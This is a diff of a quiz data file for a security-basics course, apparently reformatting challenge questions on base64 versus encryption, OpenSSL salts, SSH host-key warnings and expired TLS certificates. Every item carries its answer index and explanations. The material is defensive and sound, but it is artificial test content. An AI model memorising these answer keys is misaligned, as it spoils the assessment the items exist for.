+                "3": "Cipher suite strength was fine (TLS_AES_256_GCM_SHA384); the bug was the overly broad grep pattern."
+              }
+            },
+            {
+              "q": "A developer says, 'The cert says CN=shop.example.com and DNS points shop.example.com to this IP, so why do we need a CA?' What are they missing?",
+              "o": [
+                "DNS cannot resolve subdomains like shop.example.com",
+                "Anyone can write any CN into a self-signed cert, and standard DNS is not cryptographic proof of identity; the CA verifies domain ownership",
+                "CAs are only needed to speed up HTTPS loading",
+                "Browsers ignore DNS completely when using HTTPS"
+              ],
+              "a": 1,
+              "why": "Anyone can create a fake certificate with CN=shop.example.com, and DNS can be spoofed. A trusted CA independently verifies domain control before signing.",
+              "d": {
+                "0": "DNS resolves subdomains routinely.",
+                "2": "CAs provide trust verification, not connection speed.",
+                "3": "Browsers still use DNS first to find the server's IP address."
+              }
+            }
+          ]
+        }
       ],
-      challenge: [
-        { q: "A backup script stores 'the encrypted password' as c2VjcmV0cGFzczE= in a config file. What is the correct review finding?", o: ["The value is properly protected — base64 output cannot be reversed without a key", "The value is encoded, not encrypted; anyone who reads the config can decode it", "The value is hashed, so it should be verified rather than decoded at runtime", "The value must be re-encoded with a salt before it is safe to store"], a: 1, why: "Base64 is representation with zero secrecy; a stored credential needs encryption or a proper secret store, not an encoding.", d: {"0":"Tempting because base64 output looks opaque — but opacity is not secrecy; the string reverses with any tool and no key, which is why it is a finding and not protection.","2":"This is the three-operations discipline: base64 is encoding — reversible by anyone — so a stored credential needs encryption or a secret store, not an alphabet change.","3":"Tempting because hashes are the 'safe storage' answer — but a hash cannot be decoded at runtime, and the app needs the password; hashing solves a different problem (verification) entirely."} },
-        { q: "note.txt hashes to d66086d3...ae27e and note.enc decrypts to 'secretpass1' with spring-meadow-7. What changes if you re-encrypt the same plaintext with the same passphrase?", ctx: `$ sha256sum note.txt\nd66086d3dad88379ae3aa038282b3978574132262d4b8505660ab78c2e2ae27e  note.txt\n$ openssl enc -d -aes-256-cbc -pbkdf2 -in note.enc -pass pass:spring-meadow-7\nsecretpass1`, o: ["The ciphertext will be identical — the key and plaintext fully determine it", "The ciphertext will differ — the per-file random salt changes the derived key", "The digest will change while the ciphertext stays the same", "Nothing changes — openssl refuses to encrypt identical input twice"], a: 1, why: "The Salted__ header carries a fresh random salt per run, so key derivation and therefore the ciphertext differ even for identical input.", d: {"0":"Tempting because deterministic ciphers suggest identical output — but openssl adds a per-file random salt before key derivation, so the derived KEY differs and the ciphertext follows.","2":"This is the Salted__ header at work: fresh random salt per run, different derived key, different ciphertext — even for byte-identical input.","3":"Tempting because hashing IS involved in derivation — but the digest of note.txt is untouched by re-encryption; the salt affects the derived key, not the file's fingerprint."} },
-        { q: "During an SSH outage, a teammate re-runs the first connection to db01 and accepts a changed host-key fingerprint without checking. What is the concrete exposure?", o: ["The client re-sends its private key to the new host key's owner", "A man-in-the-middle presenting its own host key is now trusted as db01", "The known_hosts entry for db01 is permanently deleted by the client", "ed25519 fingerprints change on every reboot, so the event is normal"], a: 1, why: "A changed fingerprint can mean a rebuilt server or an interception; accepting without out-of-band verification hands trust to whoever answered.", d: {"0":"Tempting because 'private keys get sent' is a common fear — but the design's core property is that the private half never crosses the wire; what is exposed is TRUST, not key material.","2":"This is the TOFU trap: an unchecked changed fingerprint lets a man-in-the-middle's host key stand in for db01's — the acceptance itself is the exposure.","3":"Tempting because known_hosts errors do delete-looking things — but accepting appends or updates an entry; it deletes nothing. The risk is in which key got trusted, not in a removal."} },
-        { q: "s_client shows issuer CN=R3, O=Let's Encrypt, Not after Apr 2 2026, and today is May 12 2026. Management asks why the site works internally but browsers warn externally.", o: ["The internal trust store still holds the expired root, masking the warning", "Internal clients may skip or suppress verification; external browsers enforce the Not after date and fail", "The issuer R3 only validates traffic that stays inside the network", "TLS 1.3 negotiation differs between internal and external paths"], a: 1, why: "Expiry fails any client that actually verifies; 'it works internally' points to verification being skipped there, not to a different certificate.", d: {"0":"Tempting because trust stores differ across machines — but the artifact's certificate is expired, and an expired certificate fails verification everywhere verification actually runs.","2":"This is the verification asymmetry: expiry fails any client that enforces it, so 'works internally' means internal clients skip or suppress verification — not that the certificate is fine.","3":"Tempting because the issuer name invites network theories — but CA validation does not depend on traffic location; R3's signature is checked identically from anywhere."} },
-        { q: "Which one-line recall correctly separates the three artifact outputs from this module — c2VjcmV0cGFzczE=, d66086d3...ae27e, and the Salted__ note.enc?", o: ["All three are one-way outputs; only length distinguishes them", "base64 = anyone reverses; sha256 = one-way; note.enc = key-required", "base64 = one-way; sha256 = key-required; note.enc = anyone reverses", "All three are encrypted forms; the difference is which tool reverses them"], a: 1, why: "Encoding is representation, hashing is a fingerprint, encryption is secret-gated reversal — the recall line must keep those three separate.", d: {"0":"Tempting because all three strings look equally unreadable — but length and alphabet are surface features; the operations differ in reversibility, which is the whole lesson.","2":"This assigns each operation its defining reversibility: base64 anyone reverses, sha256 one-way, note.enc key-required — the compressed rule the module exists to teach.","3":"Tempting because rotation of the three labels feels systematic — but it inverts two cells: base64 needs no key and ciphertext is reversible. Walk each artifact output and ask what undoes it."} },
-      ],
-    },
-  ],
+      "challenge": [
+        {
+          "q": "A config file stores DB_PASSWORD=c2VjcmV0cGFzczE= with the comment 'encrypted'. What should your security review say?",
+          "o": [
+            "Approved: Base64 cannot be reversed without a secret key",
+            "Fail: Base64 is encoding, not encryption; anyone who reads the config can decode the password instantly",
+            "Approved: it is a one-way SHA-256 hash",
+            "Only needs a salt added to Base64 to be safe"
+          ],
+          "a": 1,
+          "why": "Base64 is plain encoding with zero secrecy. Real secrets belong in a secrets manager or encrypted with a protected key.",
+          "d": {
+            "0": "Base64 uses no key at all and decodes back to plaintext in one command.",
+            "2": "Base64 is reversible encoding, not a one-way hash.",
+            "3": "Adding a salt to Base64 still leaves it completely reversible without a key."
+          }
+        },
+        {
+          "q": "You encrypt note.txt with OpenSSL (-aes-256-cbc -pbkdf2 -salt) using passphrase 'spring-meadow-7'. What happens if you run the exact same command again?",
+          "o": [
+            "The output file is byte-for-byte identical",
+            "The output ciphertext is different because OpenSSL generates a fresh random salt each run",
+            "The SHA-256 hash of note.txt changes",
+            "OpenSSL refuses to encrypt the same file twice"
+          ],
+          "a": 1,
+          "why": "The -salt flag generates new random salt bytes on every run, so the derived key/IV and output ciphertext are always unique.",
+          "d": {
+            "0": "With -salt enabled, identical inputs intentionally produce different ciphertexts.",
+            "2": "Encrypting note.txt into note.enc does not modify the original note.txt file.",
+            "3": "OpenSSL happily encrypts the same input as many times as you ask."
+          }
+        },
+        {
+          "q": "During an outage, a teammate connects to db01 via SSH, sees a changed host key fingerprint warning, and accepts it without verifying. What is the risk?",
+          "o": [
+            "SSH automatically emails their private key to the server",
+            "They may have just trusted a Man-in-the-Middle attacker pretending to be db01",
+            "SSH permanently deletes the known_hosts file",
+            "Ed25519 host keys change on every reboot, so this is normal"
+          ],
+          "a": 1,
+          "why": "A changed host key means either the server was rebuilt or someone is intercepting your connection. Always verify out-of-band before trusting it.",
+          "d": {
+            "0": "SSH never transmits your private key over the network.",
+            "2": "Accepting a new key updates or adds an entry; it does not wipe known_hosts.",
+            "3": "Server host keys stay the same across reboots unless regenerated or the server is rebuilt."
+          }
+        },
+        {
+          "q": "shop.example.com's TLS certificate expired on Apr 2, 2026 (today is May 12, 2026). Management asks why internal scripts still work while public browsers show a warning.",
+          "o": [
+            "Internal browsers ignore the system clock",
+            "Internal scripts are likely skipping certificate verification, while public browsers strictly enforce the expiration date",
+            "Let's Encrypt only checks expiry on external IPs",
+            "TLS 1.3 only works externally"
+          ],
+          "a": 1,
+          "why": "An expired certificate fails any client that verifies it. When internal tools still work, they are usually running with verification disabled (like curl -k).",
+          "d": {
+            "0": "Browsers always check expiry against the system clock unless verification is bypassed.",
+            "2": "The certificate's 'Not after' date is inside the cert itself and applies everywhere.",
+            "3": "TLS 1.3 works identically on internal and external networks."
+          }
+        },
+        {
+          "q": "Which one-line rule correctly separates the three outputs from this module (Base64, SHA-256, and AES note.enc)?",
+          "o": [
+            "All three are one-way; only their lengths differ",
+            "Base64 = anyone reverses; SHA-256 = one-way fingerprint; AES note.enc = key required to reverse",
+            "Base64 = one-way; SHA-256 = key required; AES note.enc = anyone reverses",
+            "All three are encryption algorithms with different key sizes"
+          ],
+          "a": 1,
+          "why": "Encoding is open formatting, hashing is one-way integrity, and encryption is secret-key confidentiality.",
+          "d": {
+            "0": "Only SHA-256 is one-way; Base64 and AES are both reversible.",
+            "2": "This swaps the three definitions.",
+            "3": "Only AES is encryption; Base64 is encoding and SHA-256 is hashing."
+          }
+        }
+      ]
+    }
+  ]
 });
